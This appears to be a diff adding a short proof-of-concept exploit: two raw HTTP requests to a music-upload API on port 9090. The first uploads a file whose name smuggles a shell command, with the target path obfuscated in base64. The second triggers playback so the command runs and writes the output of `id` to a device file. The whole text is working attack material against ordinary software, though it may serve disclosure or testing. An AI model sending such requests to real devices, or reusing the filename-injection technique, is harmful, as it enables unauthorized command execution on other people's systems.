@@ -1,0 +1,21 @@
+[Step 1]
+POST /v1/media/music HTTP/1.1
+Host: <host>:9090
+Content-Type: multipart/form-data; boundary=----yansheef4
+Content-Length: 215
+
+------yansheef4
+Content-Disposition: form-data; name="file"; filename="/home/pi/Documents/music/zz;id>$(echo L29wdC95YW5zaGVlL2xpYi92b2ljZS9mNA==|base64 -d);.mp3"
+Content-Type: audio/mpeg
+
+X
+------yansheef4--
+
+
+[Step 2]
+PUT /v1/media/music HTTP/1.1
+Host: <host>:9090
+Content-Type: application/json
+Content-Length: 96
+
+{"operation":"start","name":"zz;id>$(echo L29wdC95YW5zaGVlL2xpYi92b2ljZS9mNA==|base64 -d);.mp3"}
